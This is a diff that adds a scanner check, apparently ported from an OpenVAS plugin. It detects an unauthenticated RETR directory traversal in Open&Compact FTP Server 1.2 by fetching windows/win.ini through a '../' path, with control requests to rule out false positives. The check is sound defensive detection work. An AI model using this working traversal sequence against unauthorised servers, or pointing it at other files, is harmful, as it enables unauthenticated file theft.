@@ -1,0 +1,529 @@
+# Open&Compact FTP Server (Open-FTPD, "Gabriel's FTP Server") <= 1.2 — directory traversal in RETR
+# (no CVE; same release as the CVE-2010-2620 authentication bypass).
+#
+# The server runs RETR without a login (see the authentication bypass feed) and does not remove "../"
+# from the path, so any file of the Windows host can be read. Detection (benign real-exploitation proof,
+# read-only): on a server whose greeting identifies Open-FTPD, never sending USER/PASS, request a
+# passive data connection and RETR ../../../../../../../../../../../../windows/win.ini; the
+# content of that world-readable file must arrive on the data connection (QoD 75).
+#   * Baseline control: the plain path windows/win.ini (no "..") must be REFUSED (550/553/450); a
+#     share rooted at C:\ serves it anyway and is not reported.
+#   * Control: the same traversal through a random absent directory must be refused as well, so a
+#     server that serves win.ini for any RETR ending in that name is not reported. Fail-closed:
+#     a control that could not run gives no finding.
+# Only PASV, RETR of a system file, and QUIT are sent; USER/PASS are never sent. Late replies are
+# re-read instead of shifting the dialogue.
+#
+# Ported from OpenVAS/Greenbone NVT 2013/gb_open_n_compact_ftpd_server_mult_vuln.nasl
+# (GPL-2.0-only). Improvements: the NASL needs a login from the scan's knowledge base and matches a
+# loose "WINDOWS" word; here no login is needed, the file content is matched, and two controls are applied.
+uid: 8fd496c2-aafc-4caf-94bd-640e204dab04
+name: "Open&Compact FTP Server (Open-FTPD) RETR directory traversal"
+description: |
+  Detects the directory traversal in Open&Compact FTP Server (Open-FTPD, "Gabriel's FTP Server")
+  1.2 and earlier, which does not remove ../ sequences from the path given to RETR. On a server
+  whose greeting identifies Open-FTPD, the test never sends USER or PASS: it requests a passive
+  data connection and retrieves ../../../../../../../../../../../../windows/win.ini, a world-readable
+  Windows file, and requires its content on the data connection. The plain path windows/win.ini
+  and the same traversal through a random absent directory must both be refused, so a server rooted at
+  the system drive or one that serves the file for any request is not reported. Only the system file
+  is read.
+cves: []
+severity: critical
+category: file-read
+confidence_base: 0.30
+tags: [open-ftpd, open-compact-ftp, gabriels-ftp-server, ftp, directory-traversal, windows]
+services: [ftp]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.exploit-db.com/exploits/27556"
+  # OpenVAS/Greenbone NASL 2013/gb_open_n_compact_ftpd_server_mult_vuln.nasl (GPL-2.0-only)
+
+steps:
+  - id: tok
+    action: script
+    code: 'rand_hex(6)'
+    store_as: tok
+
+  - id: init-ftpo
+    action: set_var
+    var_name: ftpo
+    var_value: {banner: "", connected: false}
+  - id: init-greet-late
+    action: set_var
+    var_name: greet_late
+    var_value: {response: ""}
+  - id: init-probe-pasv
+    action: set_var
+    var_name: probe_pasv
+    var_value: {response: ""}
+  - id: init-probe-pasv-late
+    action: set_var
+    var_name: probe_pasv_late
+    var_value: {response: ""}
+  - id: init-probe-port
+    action: set_var
+    var_name: probe_port
+    var_value: 0
+  - id: init-probe-dopen
+    action: set_var
+    var_name: probe_dopen
+    var_value: {connected: false}
+  - id: init-probe-retr
+    action: set_var
+    var_name: probe_retr
+    var_value: {response: ""}
+  - id: init-probe-dat
+    action: set_var
+    var_name: probe_dat
+    var_value: {response: ""}
+  - id: init-probe-dat-late
+    action: set_var
+    var_name: probe_dat_late
+    var_value: {response: ""}
+  - id: init-probe-fin-late
+    action: set_var
+    var_name: probe_fin_late
+    var_value: {response: ""}
+  - id: init-probe-res
+    action: set_var
+    var_name: probe_res
+    var_value: {file: false, refused: false, unrefused: false}
+  - id: init-base-pasv
+    action: set_var
+    var_name: base_pasv
+    var_value: {response: ""}
+  - id: init-base-pasv-late
+    action: set_var
+    var_name: base_pasv_late
+    var_value: {response: ""}
+  - id: init-base-port
+    action: set_var
+    var_name: base_port
+    var_value: 0
+  - id: init-base-dopen
+    action: set_var
+    var_name: base_dopen
+    var_value: {connected: false}
+  - id: init-base-retr
+    action: set_var
+    var_name: base_retr
+    var_value: {response: ""}
+  - id: init-base-dat
+    action: set_var
+    var_name: base_dat
+    var_value: {response: ""}
+  - id: init-base-dat-late
+    action: set_var
+    var_name: base_dat_late
+    var_value: {response: ""}
+  - id: init-base-fin-late
+    action: set_var
+    var_name: base_fin_late
+    var_value: {response: ""}
+  - id: init-base-res
+    action: set_var
+    var_name: base_res
+    var_value: {file: false, refused: false, unrefused: false}
+  - id: init-ctrl-pasv
+    action: set_var
+    var_name: ctrl_pasv
+    var_value: {response: ""}
+  - id: init-ctrl-pasv-late
+    action: set_var
+    var_name: ctrl_pasv_late
+    var_value: {response: ""}
+  - id: init-ctrl-port
+    action: set_var
+    var_name: ctrl_port
+    var_value: 0
+  - id: init-ctrl-dopen
+    action: set_var
+    var_name: ctrl_dopen
+    var_value: {connected: false}
+  - id: init-ctrl-retr
+    action: set_var
+    var_name: ctrl_retr
+    var_value: {response: ""}
+  - id: init-ctrl-dat
+    action: set_var
+    var_name: ctrl_dat
+    var_value: {response: ""}
+  - id: init-ctrl-dat-late
+    action: set_var
+    var_name: ctrl_dat_late
+    var_value: {response: ""}
+  - id: init-ctrl-fin-late
+    action: set_var
+    var_name: ctrl_fin_late
+    var_value: {response: ""}
+  - id: init-ctrl-res
+    action: set_var
+    var_name: ctrl_res
+    var_value: {file: false, refused: false, unrefused: false}
+
+  - id: open
+    action: tcp_open
+    handle: ftp
+    port: "{{port}}"
+    read_banner: true
+    timeout_secs: 10
+    store_as: ftpo
+
+  # The multi-line greeting ends with a "220 " line; read it if it came late.
+  - id: greet-wait
+    action: sleep
+    condition: 'ftpo.connected == true && (type_of(ftpo.banner) != "string" || !ereg("(^|\\n)220 ", ftpo.banner))'
+    duration_ms: 4000
+
+  - id: greet-late
+    action: tcp_send
+    condition: 'ftpo.connected == true && (type_of(ftpo.banner) != "string" || !ereg("(^|\\n)220 ", ftpo.banner))'
+    handle: ftp
+    send: ""
+    store_as: greet_late
+
+  - id: product
+    action: script
+    code: |
+      let g = "";
+      if type_of(ftpo.banner) == "string" { g += ftpo.banner; }
+      if type_of(greet_late.response) == "string" { g += "\n" + greet_late.response; }
+      let v = "";
+      if ereg("Gabriel's FTP Server", g) {
+        v = "Open-FTPD";
+        let m = eregmatch("\\*\\*\\s+([\\w./-]+) Release", g);
+        if m.len() > 1 { v += " " + m[1]; }
+      }
+      v
+    store_as: product
+
+  - id: probe-pasv
+    action: tcp_send
+    condition: 'product != ""'
+    handle: ftp
+    send: "PASV\r\n"
+    store_as: probe_pasv
+
+  - id: probe-pasv-wait
+    action: sleep
+    condition: 'product != "" && (type_of(probe_pasv.response) != "string" || !ereg("(^|\\n)[1-5][0-9][0-9][ -]", probe_pasv.response))'
+    duration_ms: 3000
+
+  - id: probe-pasv-late
+    action: tcp_send
+    condition: 'product != "" && (type_of(probe_pasv.response) != "string" || !ereg("(^|\\n)[1-5][0-9][0-9][ -]", probe_pasv.response))'
+    handle: ftp
+    send: ""
+    store_as: probe_pasv_late
+
+  - id: probe-port
+    action: script
+    condition: 'product != ""'
+    code: |
+      let t = "";
+      if type_of(probe_pasv.response) == "string" { t += probe_pasv.response; }
+      if type_of(probe_pasv_late.response) == "string" { t += "\n" + probe_pasv_late.response; }
+      let p = 0;
+      let m = eregmatch("(?m)^227 [^\r\n]*?\\d+,\\d+,\\d+,\\d+,(\\d+),(\\d+)", t);
+      if m.len() > 2 { p = int(m[1]) * 256 + int(m[2]); }
+      if p <= 0 || p >= 65536 { p = 0; }
+      p
+    store_as: probe_port
+
+  - id: probe-dopen
+    action: tcp_open
+    condition: "probe_port > 0"
+    handle: data
+    port: "{{probe_port}}"
+    timeout_secs: 10
+    store_as: probe_dopen
+
+  - id: probe-retr
+    action: tcp_send
+    condition: "probe_dopen.connected == true"
+    handle: ftp
+    send: "RETR ../../../../../../../../../../../../windows/win.ini\r\n"
+    store_as: probe_retr
+
+  - id: probe-dat
+    action: tcp_send
+    condition: "probe_dopen.connected == true"
+    handle: data
+    send: ""
+    store_as: probe_dat
+
+  - id: probe-dat-wait
+    action: sleep
+    condition: 'probe_dopen.connected == true && type_of(probe_dat.response) != "string" && type_of(probe_retr.response) == "string" && ereg("(^|\\n)1[0-9][0-9][ -]", probe_retr.response)'
+    duration_ms: 3000
+
+  - id: probe-dat-late
+    action: tcp_send
+    condition: 'probe_dopen.connected == true && type_of(probe_dat.response) != "string" && type_of(probe_retr.response) == "string" && ereg("(^|\\n)1[0-9][0-9][ -]", probe_retr.response)'
+    handle: data
+    send: ""
+    store_as: probe_dat_late
+
+  - id: probe-dclose
+    action: tcp_close
+    handle: data
+
+  - id: probe-fin-wait
+    action: sleep
+    condition: 'probe_dopen.connected == true && (type_of(probe_retr.response) != "string" || !ereg("(^|\\n)[2-5][0-9][0-9][ -]", probe_retr.response))'
+    duration_ms: 3000
+
+  - id: probe-fin-late
+    action: tcp_send
+    condition: 'probe_dopen.connected == true && (type_of(probe_retr.response) != "string" || !ereg("(^|\\n)[2-5][0-9][0-9][ -]", probe_retr.response))'
+    handle: ftp
+    send: ""
+    store_as: probe_fin_late
+
+  - id: probe-res
+    action: script
+    condition: "probe_dopen.connected == true"
+    code: |
+      let r = "";
+      if type_of(probe_retr.response) == "string" { r += probe_retr.response; }
+      if type_of(probe_fin_late.response) == "string" { r += "\n" + probe_fin_late.response; }
+      let d = "";
+      if type_of(probe_dat.response) == "string" { d += probe_dat.response; }
+      if type_of(probe_dat_late.response) == "string" { d += probe_dat_late.response; }
+      #{ file: ereg("(?i)(; for 16-bit app support|\\[fonts\\])", d), refused: ereg("(^|\n)(550|553|450)[ -]", r), unrefused: ereg("(^|\n)(1[0-9][0-9]|226)[ -]", r) && !ereg("(^|\n)(550|553|450|530)[ -]", r) }
+    store_as: probe_res
+
+  - id: base-pasv
+    action: tcp_send
+    condition: 'probe_res.file == true'
+    handle: ftp
+    send: "PASV\r\n"
+    store_as: base_pasv
+
+  - id: base-pasv-wait
+    action: sleep
+    condition: 'probe_res.file == true && (type_of(base_pasv.response) != "string" || !ereg("(^|\\n)[1-5][0-9][0-9][ -]", base_pasv.response))'
+    duration_ms: 3000
+
+  - id: base-pasv-late
+    action: tcp_send
+    condition: 'probe_res.file == true && (type_of(base_pasv.response) != "string" || !ereg("(^|\\n)[1-5][0-9][0-9][ -]", base_pasv.response))'
+    handle: ftp
+    send: ""
+    store_as: base_pasv_late
+
+  - id: base-port
+    action: script
+    condition: 'probe_res.file == true'
+    code: |
+      let t = "";
+      if type_of(base_pasv.response) == "string" { t += base_pasv.response; }
+      if type_of(base_pasv_late.response) == "string" { t += "\n" + base_pasv_late.response; }
+      let p = 0;
+      let m = eregmatch("(?m)^227 [^\r\n]*?\\d+,\\d+,\\d+,\\d+,(\\d+),(\\d+)", t);
+      if m.len() > 2 { p = int(m[1]) * 256 + int(m[2]); }
+      if p <= 0 || p >= 65536 { p = 0; }
+      p
+    store_as: base_port
+
+  - id: base-dopen
+    action: tcp_open
+    condition: "base_port > 0"
+    handle: data
+    port: "{{base_port}}"
+    timeout_secs: 10
+    store_as: base_dopen
+
+  - id: base-retr
+    action: tcp_send
+    condition: "base_dopen.connected == true"
+    handle: ftp
+    send: "RETR windows/win.ini\r\n"
+    store_as: base_retr
+
+  - id: base-dat
+    action: tcp_send
+    condition: "base_dopen.connected == true"
+    handle: data
+    send: ""
+    store_as: base_dat
+
+  - id: base-dat-wait
+    action: sleep
+    condition: 'base_dopen.connected == true && type_of(base_dat.response) != "string" && type_of(base_retr.response) == "string" && ereg("(^|\\n)1[0-9][0-9][ -]", base_retr.response)'
+    duration_ms: 3000
+
+  - id: base-dat-late
+    action: tcp_send
+    condition: 'base_dopen.connected == true && type_of(base_dat.response) != "string" && type_of(base_retr.response) == "string" && ereg("(^|\\n)1[0-9][0-9][ -]", base_retr.response)'
+    handle: data
+    send: ""
+    store_as: base_dat_late
+
+  - id: base-dclose
+    action: tcp_close
+    handle: data
+
+  - id: base-fin-wait
+    action: sleep
+    condition: 'base_dopen.connected == true && (type_of(base_retr.response) != "string" || !ereg("(^|\\n)[2-5][0-9][0-9][ -]", base_retr.response))'
+    duration_ms: 3000
+
+  - id: base-fin-late
+    action: tcp_send
+    condition: 'base_dopen.connected == true && (type_of(base_retr.response) != "string" || !ereg("(^|\\n)[2-5][0-9][0-9][ -]", base_retr.response))'
+    handle: ftp
+    send: ""
+    store_as: base_fin_late
+
+  - id: base-res
+    action: script
+    condition: "base_dopen.connected == true"
+    code: |
+      let r = "";
+      if type_of(base_retr.response) == "string" { r += base_retr.response; }
+      if type_of(base_fin_late.response) == "string" { r += "\n" + base_fin_late.response; }
+      let d = "";
+      if type_of(base_dat.response) == "string" { d += base_dat.response; }
+      if type_of(base_dat_late.response) == "string" { d += base_dat_late.response; }
+      #{ file: ereg("(?i)(; for 16-bit app support|\\[fonts\\])", d), refused: ereg("(^|\n)(550|553|450)[ -]", r), unrefused: ereg("(^|\n)(1[0-9][0-9]|226)[ -]", r) && !ereg("(^|\n)(550|553|450|530)[ -]", r) }
+    store_as: base_res
+
+  - id: ctrl-pasv
+    action: tcp_send
+    condition: 'probe_res.file == true && base_res.file == false && base_res.refused == true'
+    handle: ftp
+    send: "PASV\r\n"
+    store_as: ctrl_pasv
+
+  - id: ctrl-pasv-wait
+    action: sleep
+    condition: 'probe_res.file == true && base_res.file == false && base_res.refused == true && (type_of(ctrl_pasv.response) != "string" || !ereg("(^|\\n)[1-5][0-9][0-9][ -]", ctrl_pasv.response))'
+    duration_ms: 3000
+
+  - id: ctrl-pasv-late
+    action: tcp_send
+    condition: 'probe_res.file == true && base_res.file == false && base_res.refused == true && (type_of(ctrl_pasv.response) != "string" || !ereg("(^|\\n)[1-5][0-9][0-9][ -]", ctrl_pasv.response))'
+    handle: ftp
+    send: ""
+    store_as: ctrl_pasv_late
+
+  - id: ctrl-port
+    action: script
+    condition: 'probe_res.file == true && base_res.file == false && base_res.refused == true'
+    code: |
+      let t = "";
+      if type_of(ctrl_pasv.response) == "string" { t += ctrl_pasv.response; }
+      if type_of(ctrl_pasv_late.response) == "string" { t += "\n" + ctrl_pasv_late.response; }
+      let p = 0;
+      let m = eregmatch("(?m)^227 [^\r\n]*?\\d+,\\d+,\\d+,\\d+,(\\d+),(\\d+)", t);
+      if m.len() > 2 { p = int(m[1]) * 256 + int(m[2]); }
+      if p <= 0 || p >= 65536 { p = 0; }
+      p
+    store_as: ctrl_port
+
+  - id: ctrl-dopen
+    action: tcp_open
+    condition: "ctrl_port > 0"
+    handle: data
+    port: "{{ctrl_port}}"
+    timeout_secs: 10
+    store_as: ctrl_dopen
+
+  - id: ctrl-retr
+    action: tcp_send
+    condition: "ctrl_dopen.connected == true"
+    handle: ftp
+    send: "RETR ../../../../../../../../../../../../noctis-absent-{{tok}}/windows/win.ini\r\n"
+    store_as: ctrl_retr
+
+  - id: ctrl-dat
+    action: tcp_send
+    condition: "ctrl_dopen.connected == true"
+    handle: data
+    send: ""
+    store_as: ctrl_dat
+
+  - id: ctrl-dat-wait
+    action: sleep
+    condition: 'ctrl_dopen.connected == true && type_of(ctrl_dat.response) != "string" && type_of(ctrl_retr.response) == "string" && ereg("(^|\\n)1[0-9][0-9][ -]", ctrl_retr.response)'
+    duration_ms: 3000
+
+  - id: ctrl-dat-late
+    action: tcp_send
+    condition: 'ctrl_dopen.connected == true && type_of(ctrl_dat.response) != "string" && type_of(ctrl_retr.response) == "string" && ereg("(^|\\n)1[0-9][0-9][ -]", ctrl_retr.response)'
+    handle: data
+    send: ""
+    store_as: ctrl_dat_late
+
+  - id: ctrl-dclose
+    action: tcp_close
+    handle: data
+
+  - id: ctrl-fin-wait
+    action: sleep
+    condition: 'ctrl_dopen.connected == true && (type_of(ctrl_retr.response) != "string" || !ereg("(^|\\n)[2-5][0-9][0-9][ -]", ctrl_retr.response))'
+    duration_ms: 3000
+
+  - id: ctrl-fin-late
+    action: tcp_send
+    condition: 'ctrl_dopen.connected == true && (type_of(ctrl_retr.response) != "string" || !ereg("(^|\\n)[2-5][0-9][0-9][ -]", ctrl_retr.response))'
+    handle: ftp
+    send: ""
+    store_as: ctrl_fin_late
+
+  - id: ctrl-res
+    action: script
+    condition: "ctrl_dopen.connected == true"
+    code: |
+      let r = "";
+      if type_of(ctrl_retr.response) == "string" { r += ctrl_retr.response; }
+      if type_of(ctrl_fin_late.response) == "string" { r += "\n" + ctrl_fin_late.response; }
+      let d = "";
+      if type_of(ctrl_dat.response) == "string" { d += ctrl_dat.response; }
+      if type_of(ctrl_dat_late.response) == "string" { d += ctrl_dat_late.response; }
+      #{ file: ereg("(?i)(; for 16-bit app support|\\[fonts\\])", d), refused: ereg("(^|\n)(550|553|450)[ -]", r), unrefused: ereg("(^|\n)(1[0-9][0-9]|226)[ -]", r) && !ereg("(^|\n)(550|553|450|530)[ -]", r) }
+    store_as: ctrl_res
+
+  - id: quit
+    action: tcp_send
+    condition: 'product != ""'
+    handle: ftp
+    send: "QUIT\r\n"
+
+  - id: close
+    action: tcp_close
+    handle: ftp
+
+  - id: verdict
+    action: script
+    code: |
+      let first = "";
+      let d = "";
+      if type_of(probe_dat.response) == "string" { d += probe_dat.response; }
+      if type_of(probe_dat_late.response) == "string" { d += probe_dat_late.response; }
+      let m = eregmatch("(?m)^([^\r\n]*\\S[^\r\n]*)", d);
+      if m.len() > 1 { first = m[1]; }
+      if strlen(first) > 80 { first = substr(first, 0, 79); }
+      let ok = probe_res.file == true && probe_res.unrefused == true
+        && base_res.file == false && base_res.refused == true
+        && ctrl_res.file == false && ctrl_res.refused == true;
+      #{ ok: ok, first: first }
+    store_as: v
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "Open&Compact FTP Server (Open-FTPD) RETR directory traversal"
+        description: "Without any USER/PASS, RETR of a ../ path to windows/win.ini returned the content of that Windows file on the data connection, while the plain path and the same traversal through an absent directory were refused: the server does not remove ../ from file names, so any file readable by the FTP service can be downloaded."
+        remediation: "No fixed Open-FTPD release is available: replace Open&Compact FTP Server with a maintained FTP server, or block access to its FTP port from untrusted networks."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "{{product}}: unauthenticated PASV + RETR ../../../../../../../../../../../../windows/win.ini returned the file (first line: {{v.first}}); the plain path and an absent-directory traversal were refused"
+      stop: true
